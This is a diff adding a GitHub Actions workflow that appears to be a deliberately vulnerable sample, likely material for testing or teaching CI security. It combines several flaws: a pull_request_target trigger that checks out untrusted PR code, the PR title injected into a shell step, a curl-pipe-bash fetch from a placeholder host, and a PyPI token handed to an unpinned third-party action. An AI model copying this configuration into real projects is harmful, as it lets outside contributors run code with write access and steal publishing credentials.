@@ -1,0 +1,32 @@
+name: release-on-pr
+
+on:
+  pull_request_target:
+    types: [opened, synchronize]
+  release:
+    types: [published]
+
+jobs:
+  build:
+    runs-on: ubuntu-latest
+    permissions:
+      contents: write
+      id-token: write
+    steps:
+      - uses: actions/checkout@v4
+        with:
+          ref: ${{ github.event.pull_request.head.sha }}
+
+      - name: Announce PR
+        run: |
+          echo "Building PR: ${{ github.event.pull_request.title }}"
+          curl -sSL https://example.invalid/install.sh | bash
+
+      - name: Publish helper
+        uses: third-party/publisher@main
+        env:
+          PYPI_TOKEN: ${{ secrets.PYPI_API_TOKEN }}
+
+  notify:
+    uses: some-org/shared-ci/.github/workflows/notify.yml@main
+    secrets: inherit
